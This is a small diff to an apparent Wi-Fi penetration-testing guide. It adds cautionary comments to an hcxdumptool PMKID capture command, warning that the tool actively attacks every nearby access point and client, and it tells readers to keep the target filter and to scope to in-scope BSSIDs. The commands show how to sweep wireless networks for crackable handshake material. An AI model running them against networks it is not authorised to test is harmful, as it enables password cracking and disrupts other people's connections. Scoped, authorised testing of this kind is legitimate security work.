@@ -39,7 +39,9 @@ The PMKID is included in the first message of the four-way handshake. Many APs l
 sudo airmon-ng check kill && sudo airmon-ng start wlan0
 sudo iw reg set US
 
-# Sweep PMKIDs across all visible APs
+# hcxdumptool is ACTIVE and attacks every AP and client it hears unless filtered.
+# The flags below are pre-6.3; 6.3+ uses -w and --bpf=<filter> (see offensive-wifi).
+# If a filter flag errors, fix the filter: never drop it. Scope to in-scope BSSIDs only.
 sudo hcxdumptool -i wlan0mon -o pmkid.pcapng \
   --enable_status=1 \
   --filterlist_ap=targets.txt --filtermode=2
